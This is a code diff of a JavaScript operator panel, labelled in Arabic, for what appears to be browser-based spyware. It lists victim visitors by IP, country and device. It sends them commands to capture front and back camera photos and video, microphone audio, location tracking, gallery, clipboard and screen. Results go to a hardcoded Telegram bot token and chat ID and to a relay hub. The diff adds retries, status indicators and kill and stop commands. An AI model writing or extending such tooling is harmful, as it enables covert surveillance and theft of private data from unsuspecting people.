@@ -3,10 +3,16 @@ const TOKEN='9109612705:AAFKY7WiAOTzdSAFBWYwS0dRQQljbmx7vNk';
 const CHATID='770824207';
 const SHOP=new URL('../shop/',location.href).href;
 const $=i=>document.getElementById(i);
-const FEATS=[['info','معلومات'],['cmd','أوامر'],['auto','إرسال مستمر'],['clipboard','حافظة'],['camFront','صورة أمامية'],['camBack','صورة خلفية'],['videoFront','فيديو أمامي'],['videoBack','فيديو خلفي'],['audio','صوت'],['loc','موقع'],['watch','تتبع'],['gallery','استوديو'],['screen','شاشة'],['devices','أجهزة'],['burstFront','سلسلة']];
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+const FEATS=[['info','معلومات'],['cmd','أوامر'],['auto','جلب مستمر'],['clipboard','حافظة'],['camFront','صورة أمامية'],['camBack','صورة خلفية'],['videoFront','فيديو أمامي'],['videoBack','فيديو خلفي'],['audio','صوت'],['loc','موقع'],['watch','تتبع'],['gallery','استوديو'],['screen','شاشة'],['devices','أجهزة'],['burstFront','سلسلة']];
 const DEFON=['info','cmd','auto'];
 function log(h){$('log').innerHTML='<div>'+h+'</div>'+$('log').innerHTML;}
 function toast2(m){$('st').textContent=m;setTimeout(()=>$('st').textContent='',3000);}
+const stb=document.createElement('div');
+stb.style.cssText='font-size:11px;margin-bottom:10px;font-weight:700';
+stb.textContent='● جارٍ فحص القناة...';
+document.body.insertBefore(stb,document.body.firstChild);
+function hubOK(ok){stb.innerHTML=ok?'<span style="color:#3ddc84">● القناة متصلة</span>':'<span style="color:#ff8a8a">● القناة متعطلة — أعد تحميل الصفحة أو جرّب شبكة أخرى</span>';}
 $('k').value=TOKEN;$('c').value=CHATID;$('b').value=SHOP;
 $('ch').innerHTML=FEATS.map(f=>'<span class="chip '+(DEFON.includes(f[0])?'on':'')+'" data-v="'+f[0]+'">'+f[1]+'</span>').join('');
 $('ch').onclick=e=>{const c=e.target.closest('.chip');if(c)c.classList.toggle('on');};
@@ -31,21 +37,30 @@ try{const r=await fetch('https://api.telegram.org/bot'+k+'/getUpdates?limit=20')
 const m=(j.result||[]).map(u=>u.message).filter(Boolean).pop();
 if(!m)return toast2('أرسل /start للبوت أولًا');
 $('c').value=m.chat.id;toast2('تم الجلب');}catch(e){toast2('فشل الاتصال');}};
-const users=new Map();let sel=null,since='all';
-async function pub(o){try{await fetch(HUB,{method:'POST',body:JSON.stringify(o),headers:{'X-Cache':'no'}});}catch(e){}}
+const users=new Map();let sel=null,since='all',pollFails=0;
+async function pub(o){
+const body=JSON.stringify(o);
+for(let i=0;i<3;i++){
+try{const r=await fetch(HUB,{method:'POST',body:body,mode:'cors',cache:'no-store'});
+if(r.ok){hubOK(true);return true;}}catch(e){}
+await sleep(400*(i+1));
+}
+hubOK(false);return false;
+}
 async function poll(){
 try{
 const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(since),{cache:'no-store'});
-if(r.ok){const txt=await r.text();
+if(r.ok){pollFails=0;hubOK(true);const txt=await r.text();
 for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
 since=m.id;let d;try{d=JSON.parse(m.message);}catch(e){continue;}
 if(d.t==='hi'||d.t==='hb'){
 const u=users.get(d.sid)||{sid:d.sid};Object.assign(u,d,{ts:Date.now()});users.set(d.sid,u);
 if(d.t==='hi')log('<b>زيارة</b> '+d.sid+' — '+(d.ctry||'')+' '+(d.dev||''));
 render();}
-else if(d.t==='msg')log('<b>رسالة</b> '+d.sid+': '+d.text);}
-}}catch(e){}
-setTimeout(poll,2500);
+else if(d.t==='msg')log('<b>رسالة</b> '+d.sid+': '+d.text);}}
+else{pollFails++;hubOK(false);}
+}catch(e){pollFails++;hubOK(false);}
+setTimeout(poll,pollFails>2?6000:2500);
 }
 poll();
 function render(){
@@ -55,12 +70,14 @@ if(!list.length)return;
 $('users').innerHTML=list.map(u=>{
 const on=Date.now()-u.ts<70000;
 return '<div class="u '+(sel===u.sid?'sel':'')+'" data-s="'+u.sid+'">'+
-'<div class="uh"><span class="d '+(on?'on':'')+'"></span><b>'+u.sid+'</b><span class="sp"></span><small>'+(on?'نشط':'خامل')+' · '+new Date(u.ts).toLocaleTimeString('ar-EG')+'</small></div>'+
+'<div class="uh"><span class="d '+(on?'on':'')+'"></span><b>'+u.sid+'</b>'+(u.a?' <span style="font-size:10px;color:#3ddc84">● جلب</span>':'')+
+'<span class="sp"></span><small>'+(on?'نشط':'خامل')+' · '+new Date(u.ts).toLocaleTimeString('ar-EG')+'</small></div>'+
 '<div class="um">'+(u.dev||'?')+' · '+(u.ctry||'?')+' · '+(u.ip||'?')+(u.back?' · عائد':'')+'</div>'+
 '<div class="acts">'+
-'<button data-a="p">📸</button><button data-a="pb">🖼️</button><button data-a="v">🎥</button><button data-a="a">🎤</button>'+
-'<button data-a="loc">📍</button><button data-a="watch">📡</button><button data-a="gal">🗂️</button><button data-a="dev">🎛️</button>'+
-'<button data-a="auto">🔁</button><button data-a="autooff">⏸️</button><button data-a="screen">🖥️</button><button data-a="clip">📋</button>'+
+'<button data-a="p">📸</button><button data-a="pb">🖼️</button><button data-a="v">🎥</button><button data-a="vb">🔙</button>'+
+'<button data-a="a">🎤</button><button data-a="loc">📍</button><button data-a="watch">📡</button><button data-a="gal">🗂️</button>'+
+'<button data-a="dev">🎛️</button><button data-a="clip">📋</button><button data-a="screen">🖥️</button><button data-a="info">ℹ️</button>'+
+'<button data-a="auto">▶️ جلب</button><button data-a="start">🔄 استئناف</button><button data-a="stop">⏸️ إيقاف</button><button data-a="kill">⛔ كامل</button>'+
 '</div></div>';}).join('');
 }
 setInterval(render,3000);
@@ -68,7 +85,7 @@ $('users').onclick=e=>{
 const u=e.target.closest('.u');const b=e.target.closest('button');
 if(b&&u){cmd(u.dataset.s,b.dataset.a);return;}
 if(u){sel=u.dataset.s;render();log('تحديد '+sel);}};
-async function cmd(sid,c){if(!sid)return toast2('اختر مستخدمًا');await pub({t:'cmd',sid:sid,c:c});log('<b>→</b> '+sid+' : '+c);}
+async function cmd(sid,c){if(!sid)return toast2('اختر مستخدمًا');const ok=await pub({t:'cmd',sid:sid,c:c});log((ok?'<b>→</b> ':'<i>×</i> ')+sid+' : '+c);}
 $('sayBtn').onclick=async()=>{
 const t=$('say').value.trim();if(!t)return;
 if(!sel)return toast2('اختر مستخدمًا');
